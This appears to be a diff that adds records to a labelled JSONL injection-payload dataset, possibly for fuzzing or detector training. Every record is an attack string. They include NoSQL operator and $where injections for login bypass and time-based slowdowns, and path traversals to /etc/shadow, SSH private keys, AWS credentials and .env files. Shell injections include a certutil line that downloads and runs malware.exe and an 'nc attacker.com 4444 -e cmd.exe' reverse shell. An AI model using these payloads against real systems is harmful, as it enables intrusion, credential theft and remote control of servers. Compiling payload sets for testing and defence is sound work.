+{"value": "login[$regex]=a.*&pass[$ne]=lol", "family": "nosql", "where": "form", "group": "nosql$regex]=a.*&pass[$ne]=lol"}
+{"value": "username=admin&password[$gt]=0", "family": "nosql", "where": "json", "group": "nosql&password[$gt]=0"}
+{"value": "' && this.account.balance>0", "family": "nosql", "where": "json", "group": "nosql' && this.account.balance>0"}
+{"value": "' && this.account.balance>500", "family": "nosql", "where": "json", "group": "nosql' && this.account.balance>0"}
+{"value": "' && this.account.points<200", "family": "nosql", "where": "form", "group": "nosql' && this.account.points<0"}
+{"value": "' && this.account.points>100", "family": "nosql", "where": "json", "group": "nosql' && this.account.points>0"}
+{"value": "' && this.account.transactions.length > 10", "family": "nosql", "where": "json", "group": "nosql' && this.account.transactions.length > "}
+{"value": "' && this.address.city!='", "family": "nosql", "where": "json", "group": "nosql' && this.address.city!='"}
+{"value": "' && this.address.state!='", "family": "nosql", "where": "json", "group": "nosql' && this.address.state!='"}
+{"value": "' && this.config!='", "family": "nosql", "where": "query", "group": "nosql' && this.config!='"}
+{"value": "' && this.config.auth.token.length > 20", "family": "nosql", "where": "json", "group": "nosql' && this.config.auth.token.length > 0"}
+{"value": "' && this.data.config!='", "family": "nosql", "where": "form", "group": "nosql' && this.data.config!='"}
+{"value": "' && this.data.config=='private", "family": "nosql", "where": "json", "group": "nosql' && this.data.config=='private"}
+{"value": "' && this.data.config=='public", "family": "nosql", "where": "form", "group": "nosql' && this.data.config=='public"}
+{"value": "' && this.data.profile!='", "family": "nosql", "where": "json", "group": "nosql' && this.data.profile!='"}
+{"value": "' && this.data.profile=='complete", "family": "nosql", "where": "json", "group": "nosql' && this.data.profile=='complete"}
+{"value": "' && this.data.profile=='public", "family": "nosql", "where": "json", "group": "nosql' && this.data.profile=='public"}
+{"value": "' && this.data.sensitive!='", "family": "nosql", "where": "json", "group": "nosql' && this.data.sensitive!='"}
+{"value": "' && this.data.sensitive=='true", "family": "nosql", "where": "json", "group": "nosql' && this.data.sensitive=='true"}
+{"value": "' && this.email!='", "family": "nosql", "where": "form", "group": "nosql' && this.email!='"}
+{"value": "admin' && this.foo!='", "family": "nosql", "where": "json", "group": "nosql' && this.foo!='"}
+{"value": "admin' && this.password!='", "family": "nosql", "where": "json", "group": "nosql' && this.password!='"}
+{"value": "' && this.password.match(/.*/)//+%00", "family": "nosql", "where": "query", "group": "nosql' && this.password.match(/.*/)// \u0000"}
+{"value": "'%20%26%26%20this.passwordzz.match(/.*/)//+%00", "family": "nosql", "where": "json", "group": "nosql' && this.passwordzz.match(/.*/)// \u0000"}
+{"value": "' && this.phone.match(/^\\d{10}$/)", "family": "nosql", "where": "json", "group": "nosql' && this.phone.match(/^\\d{0}$/)"}
+{"value": "' && this.profile.complete==true", "family": "nosql", "where": "query", "group": "nosql' && this.profile.complete==true"}
+{"value": "' && this.profile.public==true", "family": "nosql", "where": "json", "group": "nosql' && this.profile.public==true"}
+{"value": "' && this.role=='admin", "family": "nosql", "where": "query", "group": "nosql' && this.role=='admin"}
+{"value": "admin' && this.role=='admin", "family": "nosql", "where": "json", "group": "nosql' && this.role=='admin"}
+{"value": "' && this.role=='editor", "family": "nosql", "where": "query", "group": "nosql' && this.role=='editor"}
+{"value": "' && this.role=='superuser", "family": "nosql", "where": "query", "group": "nosql' && this.role=='superuser"}
+{"value": "' && this.settings.secure==false", "family": "nosql", "where": "query", "group": "nosql' && this.settings.secure==false"}
+{"value": "' && this.token!='", "family": "nosql", "where": "form", "group": "nosql' && this.token!='"}
+{"value": "' && this.token.secret!='", "family": "nosql", "where": "query", "group": "nosql' && this.token.secret!='"}
+{"value": "' || 1==1", "family": "nosql", "where": "query", "group": "nosql' || 0==0"}
+{"value": "' || this.data.access.level == 'restricted'", "family": "nosql", "where": "form", "group": "nosql' || this.data.access.level == 'restrict"}
+{"value": "' || this.data.metadata.owner == 'admin'", "family": "nosql", "where": "query", "group": "nosql' || this.data.metadata.owner == 'admin'"}
+{"value": "' || this.data.settings.auth == 'oauth'", "family": "nosql", "where": "json", "group": "nosql' || this.data.settings.auth == 'oauth'"}
+{"value": "' || this.email.endsWith('.org')", "family": "nosql", "where": "query", "group": "nosql' || this.email.endswith('.org')"}
+{"value": "' || this.group=='admin", "family": "nosql", "where": "json", "group": "nosql' || this.group=='admin"}
+{"value": "' || this.group=='manager", "family": "nosql", "where": "form", "group": "nosql' || this.group=='manager"}
+{"value": "' || this.history.actions.includes('delete')", "family": "nosql", "where": "form", "group": "nosql' || this.history.actions.includes('dele"}
+{"value": "' || this.isAdmin==true", "family": "nosql", "where": "json", "group": "nosql' || this.isadmin==true"}
+{"value": "' || this.isVerified==false", "family": "nosql", "where": "json", "group": "nosql' || this.isverified==false"}
+{"value": "' || this.password.match(/^abc/)//", "family": "nosql", "where": "json", "group": "nosql' || this.password.match(/^abc/)//"}
+{"value": "' || this.permissions.includes('write')", "family": "nosql", "where": "query", "group": "nosql' || this.permissions.includes('write')"}
+{"value": "' || this.role.includes('admin')", "family": "nosql", "where": "query", "group": "nosql' || this.role.includes('admin')"}
+{"value": "' || this.role.includes('editor')", "family": "nosql", "where": "query", "group": "nosql' || this.role.includes('editor')"}
+{"value": "' || this.role=='manager", "family": "nosql", "where": "json", "group": "nosql' || this.role=='manager"}
+{"value": "' || this.settings.security.level > 5 && this.email.match(/.*@corp.com/)", "family": "nosql", "where": "json", "group": "nosql' || this.settings.security.level > 0 &&"}
+{"value": "' || this.status=='inactive", "family": "nosql", "where": "json", "group": "nosql' || this.status=='inactive"}
+{"value": "' || this.status=='suspended", "family": "nosql", "where": "query", "group": "nosql' || this.status=='suspended"}
+{"value": "' || this.type=='basic", "family": "nosql", "where": "form", "group": "nosql' || this.type=='basic"}
+{"value": "' || this.type=='standard", "family": "nosql", "where": "json", "group": "nosql' || this.type=='standard"}
+{"value": "' || this.type=='vip", "family": "nosql", "where": "json", "group": "nosql' || this.type=='vip"}
+{"value": "' || this.verified==false", "family": "nosql", "where": "form", "group": "nosql' || this.verified==false"}
+{"value": "';for(i=0;i<200000;i++);", "family": "nosql", "where": "json", "group": "nosql';for(i=0;i<0;i  );"}
+{"value": "';for(i=0;i<500000;i++){Math.cos(i);};", "family": "nosql", "where": "json", "group": "nosql';for(i=0;i<0;i  ){math.cos(i);};"}
+{"value": "';for(i=0;i<500000;i++){Math.random();};", "family": "nosql", "where": "json", "group": "nosql';for(i=0;i<0;i  ){math.random();};"}
+{"value": "';for(i=0;i<1000000;i++){Math.sin(i);};", "family": "nosql", "where": "form", "group": "nosql';for(i=0;i<0;i  ){math.sin(i);};"}
+{"value": "';for(i=0;i<1000000;i++){};", "family": "nosql", "where": "query", "group": "nosql';for(i=0;i<0;i  ){};"}
+{"value": "';it=new%20Date();do{pt=new%20Date();}while(pt-it<5000);", "family": "nosql", "where": "query", "group": "nosql';it=new date();do{pt=new date();}while("}
+{"value": "';sleep(5000);", "family": "nosql", "where": "json", "group": "nosql';sleep(0);"}
+{"value": "';while(new Date().getTime() < start + 10000);", "family": "nosql", "where": "form", "group": "nosql';while(new date().gettime() < start   0"}
+{"value": "';while(new Date().getTime() < start + 20000);", "family": "nosql", "where": "json", "group": "nosql';while(new date().gettime() < start   0"}
+{"value": "';while(true);", "family": "nosql", "where": "form", "group": "nosql';while(true);"}
+{"value": "db.users.find({$where: 'return this.email.length > 10'})", "family": "nosql", "where": "json", "group": "nosql({$where: 'return this.email.length > 0'"}
+{"value": "db.users.find({$where: 'return this.name.length > 5'})", "family": "nosql", "where": "json", "group": "nosql({$where: 'return this.name.length > 0'}"}
+{"value": "{\"$and\": [{\"user\": \"root\"}, {\"password\": {\"$ne\": null}}]}", "family": "nosql", "where": "json", "group": "nosql{\"$and\": [{\"user\": \"root\"}, {\"password\":"}
+{"value": "{\"$and\": [{\"user\": \"test\"}, {\"password\": {\"$ne\": null}}]}", "family": "nosql", "where": "json", "group": "nosql{\"$and\": [{\"user\": \"test\"}, {\"password\":"}
+{"value": "{\"$gt\": 0}", "family": "nosql", "where": "form", "group": "nosql{\"$gt\": 0}"}
+{"value": "{\"$nor\": [{\"user\": \"admin\"}, {\"user\": \"root\"}]}", "family": "nosql", "where": "form", "group": "nosql{\"$nor\": [{\"user\": \"admin\"}, {\"user\": \"r"}
+{"value": "{\"$nor\": [{\"user\": \"test\"}, {\"user\": \"guest\"}]}", "family": "nosql", "where": "json", "group": "nosql{\"$nor\": [{\"user\": \"test\"}, {\"user\": \"gu"}
+{"value": "{\"$or\": [{\"user\": \"guest\"}, {\"user\": {\"$ne\": null}}]}", "family": "nosql", "where": "json", "group": "nosql{\"$or\": [{\"user\": \"guest\"}, {\"user\": {\"$"}
+{"value": "{\"$where\": \"function(){return this.name == 'admin';}\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"function(){return this.name "}
+{"value": "{\"$where\": \"return true\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"return true\"}"}
+{"value": "{\"$where\": \"this.active == false\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.active == false\"}"}
+{"value": "{\"$where\": \"this.age < 30\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.age < 0\"}"}
+{"value": "{\"$where\": \"this.balance < 0\"}", "family": "nosql", "where": "query", "group": "nosql{\"$where\": \"this.balance < 0\"}"}
+{"value": "{\"$where\": \"this.balance > 0\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.balance > 0\"}"}
+{"value": "{\"$where\": \"this.createdAt < new Date(2022, 0, 1)\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.createdat < new date(0,"}
+{"value": "{\"$where\": \"this.createdAt > new Date(2023, 0, 1)\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.createdat > new date(0,"}
+{"value": "{\"$where\": \"this.credentials.apiKey.match(/^[a-f0-9]{32}$/) && this.role == 'admin'\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.credentials.apikey.matc"}
+{"value": "{\"$where\": \"this.email.startsWith('test')\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.email.startswith('test'"}
+{"value": "{\"$where\": \"this.lastLogin > new Date(2024, 6, 1)\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.lastlogin > new date(0,"}
+{"value": "{\"$where\": \"this.level == 5\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.level == 0\"}"}
+{"value": "{\"$where\": \"this.level >= 10\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.level >= 0\"}"}
+{"value": "{\"$where\": \"this.logs.filter(l => l.type == 'security').length > 0 && this.role == 'manager'\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.logs.filter(l => l.type"}
+{"value": "{\"$where\": \"this.name.toLowerCase() == 'test'\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.name.tolowercase() == '"}
+{"value": "{\"$where\": \"this.name.toUpperCase() == 'ADMIN'\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.name.touppercase() == '"}
+{"value": "{\"$where\": \"this.permissions.filter(p => p.type == 'admin').length > 0 && this.balance > 10000\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.permissions.filter(p =>"}
+{"value": "{\"$where\": \"this.points < 50\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.points < 0\"}"}
+{"value": "{\"$where\": \"this.points > 500\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.points > 0\"}"}
+{"value": "{\"$where\": \"this.rating > 4\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.rating > 0\"}"}
+{"value": "{\"$where\": \"this.salary > 100000\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.salary > 0\"}"}
+{"value": "{\"$where\": \"this.score <= 100\"}", "family": "nosql", "where": "form", "group": "nosql{\"$where\": \"this.score <= 0\"}"}
+{"value": "{\"$where\": \"this.value == 1\"}", "family": "nosql", "where": "json", "group": "nosql{\"$where\": \"this.value == 0\"}"}
+{"value": "{\"password\": {\"$gt\": \"a\"}, \"username\": \"admin\"}", "family": "nosql", "where": "query", "group": "nosql{\"password\": {\"$gt\": \"a\"}, \"username\": \""}
+{"value": "{\"password\": {\"$gte\": \"b\"}, \"username\": \"manager\"}", "family": "nosql", "where": "json", "group": "nosql{\"password\": {\"$gte\": \"b\"}, \"username\": "}
+{"value": "{\"password\": {\"$lt\": \"z\"}, \"username\": \"test\"}", "family": "nosql", "where": "form", "group": "nosql{\"password\": {\"$lt\": \"z\"}, \"username\": \""}
+{"value": "{\"password\": {\"$lte\": \"z\"}, \"username\": \"guest\"}", "family": "nosql", "where": "json", "group": "nosql{\"password\": {\"$lte\": \"z\"}, \"username\": "}
+{"value": "{\"password\": {\"$regex\": \"^xyz.*\", \"$options\": \"i\"}}", "family": "nosql", "where": "json", "group": "nosql{\"password\": {\"$regex\": \"^xyz.*\", \"$opti"}
+{"value": "{\"user\": {\"$elemMatch\": {\"role\": \"admin\"}}}", "family": "nosql", "where": "form", "group": "nosql{\"user\": {\"$elemmatch\": {\"role\": \"admin\""}
+{"value": "{\"user\": {\"$elemMatch\": {\"type\": \"superuser\"}}}", "family": "nosql", "where": "query", "group": "nosql{\"user\": {\"$elemmatch\": {\"type\": \"superu"}
+{"value": "{\"user\": {\"$nin\": [\"guest\", \"test\", \"user\"]}}", "family": "nosql", "where": "json", "group": "nosql{\"user\": {\"$nin\": [\"guest\", \"test\", \"use"}
+{"value": "{\"user\": {\"$regex\": \"^a.*\", \"$options\": \"m\"}}", "family": "nosql", "where": "json", "group": "nosql{\"user\": {\"$regex\": \"^a.*\", \"$options\": "}
+{"value": "{\"username\": {\"$eq\": \"admin\"}, \"password\": {\"$regex\": \"^[0-9]\"}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$eq\": \"admin\"}, \"password"}
+{"value": "{\"username\": {\"$eq\": \"admin\"}, \"password\": {\"$regex\": \"^a\"}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$eq\": \"admin\"}, \"password"}
+{"value": "{\"username\": {\"$gte\": \"a\"}, \"password\": {\"$ne\": null}}", "family": "nosql", "where": "query", "group": "nosql{\"username\": {\"$gte\": \"a\"}, \"password\": "}
+{"value": "{\"username\": {\"$in\": [\"admin\", \"root\", \"user\"]}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$in\": [\"admin\", \"root\", \""}
+{"value": "{\"username\": {\"$lte\": \"z\"}, \"password\": {\"$ne\": null}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$lte\": \"z\"}, \"password\": "}
+{"value": "{\"username\": {\"$ne\": null}, \"password\": {\"$ne\": null}}", "family": "nosql", "where": "query", "group": "nosql{\"username\": {\"$ne\": null}, \"password\": "}
+{"value": "{\"username\": {\"$not\": {\"$eq\": \"root\"}}, \"password\": {\"$ne\": null}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$not\": {\"$eq\": \"root\"}}, "}
+{"value": "{\"username\": {\"$not\": {\"$eq\": \"user\"}}, \"password\": {\"$ne\": null}}", "family": "nosql", "where": "query", "group": "nosql{\"username\": {\"$not\": {\"$eq\": \"user\"}}, "}
+{"value": "{\"username\": {\"$regex\": \"^adm.*\", \"$options\": \"i\"}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$regex\": \"^adm.*\", \"$opti"}
+{"value": "{\"username\": {\"$regex\": \"^test.*\", \"$options\": \"i\"}}", "family": "nosql", "where": "json", "group": "nosql{\"username\": {\"$regex\": \"^test.*\", \"$opt"}
+{"value": "{\"username\": {\"$regex\": \"^u.*r$\", \"$options\": \"i\"}}", "family": "nosql", "where": "form", "group": "nosql{\"username\": {\"$regex\": \"^u.*r$\", \"$opti"}
+{"value": "file_exists('phar://exploit.phar/x.txt')", "family": "path", "where": "query", "group": "path('phar://exploit.phar/x.txt')"}
+{"value": "h=b({'alg':'HS256','kid':'../../../../var/www/html/static/css/app.css'})", "family": "path", "where": "json", "group": "path({'alg':'hs0','kid':'../../../../var/www"}
+{"value": "../../../../../../../dev/null", "family": "path", "where": "query", "group": "path../../../../../../../dev/null"}
+{"value": "../../../../../../dev/null", "family": "path", "where": "query", "group": "path../../../../../../dev/null"}
+{"value": "../../../../../../dev/null\\u0000", "family": "path", "where": "form", "group": "path../../../../../../dev/null\\u0"}
+{"value": "../../../../../../etc/hostname", "family": "path", "where": "query", "group": "path../../../../../../etc/hostname"}
+{"value": "../../../../../etc/aliases", "family": "path", "where": "query", "group": "path../../../../../etc/aliases"}
+{"value": "../../../../../etc/cron.d", "family": "path", "where": "json", "group": "path../../../../../etc/cron.d"}
+{"value": "../../../../../etc/cron.daily", "family": "path", "where": "form", "group": "path../../../../../etc/cron.daily"}
+{"value": "../../../../../etc/cron.hourly", "family": "path", "where": "query", "group": "path../../../../../etc/cron.hourly"}
+{"value": "../../../../../etc/cron.monthly", "family": "path", "where": "query", "group": "path../../../../../etc/cron.monthly"}
+{"value": "../../../../../etc/cron.weekly", "family": "path", "where": "json", "group": "path../../../../../etc/cron.weekly"}
+{"value": "../../../../../etc/hosts.deny", "family": "path", "where": "json", "group": "path../../../../../etc/hosts.deny"}
+{"value": "../../../../../etc/logrotate.conf", "family": "path", "where": "json", "group": "path../../../../../etc/logrotate.conf"}
+{"value": "../../../../../etc/pam.d/sshd", "family": "path", "where": "query", "group": "path../../../../../etc/pam.d/sshd"}
+{"value": "../../../../../etc/passwd%00", "family": "path", "where": "form", "group": "path../../../../../etc/passwd\u0000"}
+{"value": "../../../../../etc/profile", "family": "path", "where": "query", "group": "path../../../../../etc/profile"}
+{"value": "../../../../../etc/resolv.conf", "family": "path", "where": "query", "group": "path../../../../../etc/resolv.conf"}
+{"value": "../../../../../etc/security/access.conf", "family": "path", "where": "json", "group": "path../../../../../etc/security/access.conf"}
+{"value": "../../../../../etc/security/limits.d", "family": "path", "where": "json", "group": "path../../../../../etc/security/limits.d"}
+{"value": "../../../../../etc/security/pam_env.conf", "family": "path", "where": "json", "group": "path../../../../../etc/security/pam_env.conf"}
+{"value": "../../../../../etc/security/pwquality.conf", "family": "path", "where": "query", "group": "path../../../../../etc/security/pwquality.co"}
+{"value": "../../../../../etc/sysconfig/sshd", "family": "path", "where": "query", "group": "path../../../../../etc/sysconfig/sshd"}
+{"value": "../../../../../etc/sysctl.conf", "family": "path", "where": "json", "group": "path../../../../../etc/sysctl.conf"}
+{"value": "../../../../../etc/syslog.conf", "family": "path", "where": "form", "group": "path../../../../../etc/syslog.conf"}
+{"value": "../../../../../proc/self/cgroup", "family": "path", "where": "form", "group": "path../../../../../proc/self/cgroup"}
+{"value": "../../../../../proc/self/comm", "family": "path", "where": "json", "group": "path../../../../../proc/self/comm"}
+{"value": "../../../../../proc/self/environ", "family": "path", "where": "json", "group": "path../../../../../proc/self/environ"}
+{"value": "../../../../../proc/self/limits", "family": "path", "where": "json", "group": "path../../../../../proc/self/limits"}
+{"value": "../../../../../proc/self/loginuid", "family": "path", "where": "json", "group": "path../../../../../proc/self/loginuid"}
+{"value": "../../../../../proc/self/maps", "family": "path", "where": "query", "group": "path../../../../../proc/self/maps"}
+{"value": "../../../../../proc/self/status", "family": "path", "where": "json", "group": "path../../../../../proc/self/status"}
+{"value": "../../../../../var/log/dmesg", "family": "path", "where": "form", "group": "path../../../../../var/log/dmesg"}
+{"value": "../../../../../var/log/secure", "family": "path", "where": "form", "group": "path../../../../../var/log/secure"}
+{"value": "../../../../../var/www/html/.htpasswd", "family": "path", "where": "json", "group": "path../../../../../var/www/html/.htpasswd"}
+{"value": "../../../../etc/crontab", "family": "path", "where": "query", "group": "path../../../../etc/crontab"}
+{"value": "../../../../etc/fstab", "family": "path", "where": "form", "group": "path../../../../etc/fstab"}
+{"value": "../../../../etc/network/interfaces", "family": "path", "where": "form", "group": "path../../../../etc/network/interfaces"}
+{"value": "../../../../etc/security/limits.conf", "family": "path", "where": "json", "group": "path../../../../etc/security/limits.conf"}
+{"value": "../../../../etc/ssl/jwt/pub.pem", "family": "path", "where": "form", "group": "path../../../../etc/ssl/jwt/pub.pem"}
+{"value": "../../../../etc/sysconfig/network", "family": "path", "where": "json", "group": "path../../../../etc/sysconfig/network"}
+{"value": "../../../../var/log/apache2/access.log", "family": "path", "where": "query", "group": "path../../../../var/log/apache0/access.log"}
+{"value": "../../../../var/log/auth.log", "family": "path", "where": "json", "group": "path../../../../var/log/auth.log"}
+{"value": "../../../../var/log/messages", "family": "path", "where": "query", "group": "path../../../../var/log/messages"}
+{"value": "../../../../var/log/nginx/access.log", "family": "path", "where": "json", "group": "path../../../../var/log/nginx/access.log"}
+{"value": "../../../../var/log/syslog", "family": "path", "where": "json", "group": "path../../../../var/log/syslog"}
+{"value": "../../../../var/www/html/config.php", "family": "path", "where": "query", "group": "path../../../../var/www/html/config.php"}
+{"value": "../../../../var/www/html/index.php", "family": "path", "where": "json", "group": "path../../../../var/www/html/index.php"}
+{"value": "../../../../var/www/html/wp-config.php", "family": "path", "where": "form", "group": "path../../../../var/www/html/wp-config.php"}
+{"value": "../../../etc/hosts", "family": "path", "where": "json", "group": "path../../../etc/hosts"}
+{"value": "../../../etc/issue", "family": "path", "where": "query", "group": "path../../../etc/issue"}
+{"value": "../../../proc/self/cmdline", "family": "path", "where": "json", "group": "path../../../proc/self/cmdline"}
+{"value": "../../../proc/self/environ", "family": "path", "where": "form", "group": "path../../../proc/self/environ"}
+{"value": "../../../proc/self/stat", "family": "path", "where": "query", "group": "path../../../proc/self/stat"}
+{"value": "../../../uploads/av_9f3.png", "family": "path", "where": "form", "group": "path../../../uploads/av_0f0.png"}
+{"value": "../../.aws/config", "family": "path", "where": "json", "group": "path../../.aws/config"}
+{"value": "../../.aws/credentials", "family": "path", "where": "form", "group": "path../../.aws/credentials"}
+{"value": "../../.bash_history", "family": "path", "where": "query", "group": "path../../.bash_history"}
+{"value": "../../.bashrc", "family": "path", "where": "query", "group": "path../../.bashrc"}
+{"value": "../../.bashrc.d", "family": "path", "where": "query", "group": "path../../.bashrc.d"}
+{"value": "../../.composer/auth.json", "family": "path", "where": "json", "group": "path../../.composer/auth.json"}
+{"value": "../../.config/composer/composer.json", "family": "path", "where": "query", "group": "path../../.config/composer/composer.json"}
+{"value": "../../.config/configstore", "family": "path", "where": "json", "group": "path../../.config/configstore"}
+{"value": "../../.config/git/credentials", "family": "path", "where": "form", "group": "path../../.config/git/credentials"}
+{"value": "../../.config/pip/pip.conf", "family": "path", "where": "json", "group": "path../../.config/pip/pip.conf"}
+{"value": "../../.config/ssh/known_hosts", "family": "path", "where": "json", "group": "path../../.config/ssh/known_hosts"}
+{"value": "../../.docker/config.json", "family": "path", "where": "json", "group": "path../../.docker/config.json"}
+{"value": "../../.docker/daemon.json", "family": "path", "where": "query", "group": "path../../.docker/daemon.json"}
+{"value": "../../.dockerenv", "family": "path", "where": "query", "group": "path../../.dockerenv"}
+{"value": "../../.env", "family": "path", "where": "json", "group": "path../../.env"}
+{"value": "../../.env.local", "family": "path", "where": "json", "group": "path../../.env.local"}
+{"value": "../../.gemrc", "family": "path", "where": "form", "group": "path../../.gemrc"}
+{"value": "../../.git/config", "family": "path", "where": "json", "group": "path../../.git/config"}
+{"value": "../../.git/HEAD", "family": "path", "where": "json", "group": "path../../.git/head"}
+{"value": "../../.git/logs/HEAD", "family": "path", "where": "json", "group": "path../../.git/logs/head"}
+{"value": "../../.gitconfig", "family": "path", "where": "form", "group": "path../../.gitconfig"}
+{"value": "../../.gitignore", "family": "path", "where": "query", "group": "path../../.gitignore"}
+{"value": "../../.htaccess", "family": "path", "where": "json", "group": "path../../.htaccess"}
+{"value": "../../.kube/config", "family": "path", "where": "json", "group": "path../../.kube/config"}
+{"value": "../../.kube/kubeconfig", "family": "path", "where": "form", "group": "path../../.kube/kubeconfig"}
+{"value": "../../.mysql_history", "family": "path", "where": "json", "group": "path../../.mysql_history"}
+{"value": "../../.npm/package-lock.json", "family": "path", "where": "json", "group": "path../../.npm/package-lock.json"}
+{"value": "../../.npmrc", "family": "path", "where": "query", "group": "path../../.npmrc"}
+{"value": "../../.npmrc.local", "family": "path", "where": "json", "group": "path../../.npmrc.local"}
+{"value": "../../.pgpass", "family": "path", "where": "form", "group": "path../../.pgpass"}
+{"value": "../../.ssh/authorized_keys", "family": "path", "where": "query", "group": "path../../.ssh/authorized_keys"}
+{"value": "../../.ssh/config", "family": "path", "where": "form", "group": "path../../.ssh/config"}
+{"value": "../../.ssh/id_rsa", "family": "path", "where": "json", "group": "path../../.ssh/id_rsa"}
+{"value": "../../.vscode/settings.json", "family": "path", "where": "json", "group": "path../../.vscode/settings.json"}
+{"value": "../../.yarnrc", "family": "path", "where": "json", "group": "path../../.yarnrc"}
+{"value": "../../.zshrc", "family": "path", "where": "json", "group": "path../../.zshrc"}
+{"value": "../../boot.ini", "family": "path", "where": "query", "group": "path../../boot.ini"}
+{"value": "../../config/database.yml", "family": "path", "where": "json", "group": "path../../config/database.yml"}
+{"value": "../../etc/group", "family": "path", "where": "json", "group": "path../../etc/group"}
+{"value": "../../etc/passwd", "family": "path", "where": "form", "group": "path../../etc/passwd"}
+{"value": "redirect_uri=https://app.example.com/oauth/callback/..%2f..%2fout%3Furl%3Dhttps://host57.example", "family": "path", "where": "json", "group": "path../../out?url=https://attacker.tld"}
+{"value": "../../windows/win.ini", "family": "path", "where": "form", "group": "path../../windows/win.ini"}
+{"value": "../etc/shadow", "family": "path", "where": "json", "group": "path../etc/shadow"}
+{"value": "/etc/passwd", "family": "path", "where": "json", "group": "path/etc/passwd"}
+{"value": "/etc/shadow", "family": "path", "where": "json", "group": "path/etc/shadow"}
+{"value": "1;CREATE TABLE p(l text);COPY p FROM PROGRAM $$cat /etc/passwd$$;/*", "family": "path", "where": "form", "group": "path;create table p(l text);copy p from prog"}
+{"value": "file://", "family": "path", "where": "query", "group": "pathfile://"}
+{"value": "file:///etc/", "family": "path", "where": "json", "group": "pathfile:///etc/"}
+{"value": "file:///var/www/uploads/jwks.json", "family": "path", "where": "json", "group": "pathfile:///var/www/uploads/jwks.json"}
+{"value": "file://etc/passwd", "family": "path", "where": "form", "group": "pathfile://etc/passwd"}
+{"value": "phar://", "family": "path", "where": "json", "group": "pathphar://"}
+{"value": "phar:///path/to/avatar.gif", "family": "path", "where": "query", "group": "pathphar:///path/to/avatar.gif"}
+{"value": "phar://exploit.phar/test.txt", "family": "path", "where": "form", "group": "pathphar://exploit.phar/test.txt"}
+{"value": "phar://exploit.png/test.txt", "family": "path", "where": "form", "group": "pathphar://exploit.png/test.txt"}
+{"value": "phar://uploaded.gif/x", "family": "path", "where": "json", "group": "pathphar://uploaded.gif/x"}
+{"value": "SETEX key 3600 \"$(python -c 'print(\"a\"*1000000)')\"", "family": "shell", "where": "form", "group": "nosql\"$(python -c 'print(\"a\"*0)')\""}
+{"value": "$(echo $(whoami))", "family": "shell", "where": "json", "group": "shell$(echo $(whoami))"}
+{"value": "$(echo injected)", "family": "shell", "where": "json", "group": "shell$(echo injected)"}
+{"value": "$(id)", "family": "shell", "where": "json", "group": "shell$(id)"}
+{"value": "$(ps aux)", "family": "shell", "where": "form", "group": "shell$(ps aux)"}
+{"value": "$(sleep 10)", "family": "shell", "where": "form", "group": "shell$(sleep 0)"}
+{"value": "$(uname -a)", "family": "shell", "where": "json", "group": "shell$(uname -a)"}
+{"value": "echo $(whoami)", "family": "shell", "where": "json", "group": "shell$(whoami)"}
+{"value": "& certutil -urlcache -split -f http://host14.example/malware.exe malware.exe & malware.exe", "family": "shell", "where": "query", "group": "shell& certutil -urlcache -split -f http://at"}
+{"value": "& echo injected > C:\\Windows\\Temp\\injected.txt", "family": "shell", "where": "query", "group": "shell& echo injected > c:\\windows\\temp\\inject"}
+{"value": "& echo injected | findstr injected", "family": "shell", "where": "form", "group": "shell& echo injected | findstr injected"}
+{"value": "& nc attacker.com 4444 -e cmd.exe", "family": "shell", "where": "query", "group": "shell& nc attacker.com 0 -e cmd.exe"}
+{"value": "& powershell -EncodedCommand JABXAGUAYgA9ACJIZWxsbyBXb3JsZCIiOwAkAFcAZQBiAC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAuAFcAaQBuAGQAbwB3AC4AVwBhAHIAcgBhAG4AdAAiADsA", "family": "shell", "where": "form", "group": "shell& powershell -encodedcommand T"}
+{"value": "& sleep 10", "family": "shell", "where": "query", "group": "shell& sleep 0"}
+{"value": "& whoami", "family": "shell", "where": "json", "group": "shell& whoami"}
